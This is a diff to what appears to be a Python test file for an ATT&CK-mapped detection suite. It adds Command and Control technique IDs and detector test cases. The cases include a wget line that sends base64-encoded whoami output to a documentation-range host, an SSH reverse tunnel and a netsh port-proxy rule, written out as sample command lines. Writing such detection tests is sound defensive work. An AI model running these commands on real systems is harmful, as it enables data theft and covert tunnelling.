@@ -28,16 +28,22 @@ ATTACK_SUBS = {
                "T1491.002", "T1561.001", "T1561.002", "T1499.001", "T1499.002",
                "T1499.003", "T1499.004", "T1498.001", "T1498.002", "T1496.001",
                "T1496.002", "T1496.003", "T1496.004"},
+    # v14 P-DEPTH5: the 23 in-scope C2 subs; 4 more (EXCLUDED_ELSEWHERE) are
+    # claimed by the perimeter world, so the page lists 27.
+    "Command and Control": set(['T1001.001', 'T1001.002', 'T1001.003', 'T1071.001', 'T1071.002', 'T1071.003', 'T1071.005', 'T1090.001', 'T1090.002', 'T1090.004', 'T1102.001', 'T1102.003', 'T1132.001', 'T1132.002', 'T1205.001', 'T1205.002', 'T1219.001', 'T1219.002', 'T1219.003', 'T1568.001', 'T1568.003', 'T1573.001', 'T1573.002']),
 }
+EXCLUDED_ELSEWHERE = {"Command and Control": set(['T1071.004', 'T1090.003', 'T1102.002', 'T1568.002'])}
 BASELINE_PROCS = ("notepad.exe", "chrome.exe", "outlook.exe", "excel.exe", "powershell.exe",
                   "cmd.exe", "svchost.exe", "explorer.exe", "teams.exe", "code.exe",
                   "python.exe", "python3", "ssh", "bash", "net.exe", "aws", "az", "dd",
-                  "7z.exe", "git", "mstsc.exe", "reg.exe", "wmic.exe", "curl")
+                  "7z.exe", "git", "mstsc.exe", "reg.exe", "wmic.exe", "curl",
+                  "netsh.exe", "certutil.exe", "ftp.exe", "socat", "code", "wget", "ncat")
 
 
 def test_denominators_match_the_attack_pages():
     for t, subs in ATTACK_SUBS.items():
-        assert len(subs) == PER_TACTIC_SUBS[t], t
+        assert len(subs | EXCLUDED_ELSEWHERE.get(t, set())) == PER_TACTIC_SUBS[t], t
+        assert not (subs & EXCLUDED_ELSEWHERE.get(t, set()))
 
 
 def test_every_sub_is_claimed_or_skipped_with_a_reason_never_both():
@@ -92,7 +98,9 @@ def test_network_literals_are_documentation_or_private_ranges():
     # standalone dotted quads only: an SNMP OID (1.3.6.1.4.1.9.9.96...)
     # contains digit runs that look like addresses but are not.
     ip = re.compile(r"(?<![\d.])(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.(\d{1,3})(?![\d.]*\d)")
-    ok = ("192.0.2.", "198.51.100.", "203.0.113.", "10.")
+    # documentation ranges, private 10/8, plus the non-host literals the
+    # syntax itself needs: 0.0.0.0 (listen on all interfaces), loopback.
+    ok = ("192.0.2.", "198.51.100.", "203.0.113.", "10.", "0.0.0.0", "127.")
     for _t, _s, _v, cmd, _tag in D.variant_rows():
         for m in ip.finditer(cmd):
             dotted = ".".join(m.groups())
@@ -127,6 +135,9 @@ def test_one_detector_per_tactic_and_unique_sub_ownership():
 # behavioural flag-order scan BEFORE any world measurement; fixed as
 # order-independent lookaheads). Each must fire its own sub.
 REORDERED = [
+    ('Command and Control', 'T1132.001', 'bash -c "wget -q -O- http://203.0.113.80/b?d=$(whoami | base64)"'),
+    ('Command and Control', 'T1090.002', 'ssh -R 8080:localhost:80 -fN tunnel@203.0.113.20'),
+    ('Command and Control', 'T1090.001', 'netsh interface portproxy set v4tov4 listenport=8443 connectport=443 connectaddress=10.0.5.9'),
     ('Collection', 'T1560.001', 'rar.exe a -hpS3cr3t! out.rar C:\\Users\\Public\\stage\\*'),
     ('Collection', 'T1560.001', '7z.exe a -pinfected C:\\ProgramData\\o.7z C:\\ProgramData\\s\\'),
     ('Collection', 'T1560.001', 'zip -P S3cr3t -r /tmp/.cache/out.zip /home/jdoe/Documents'),
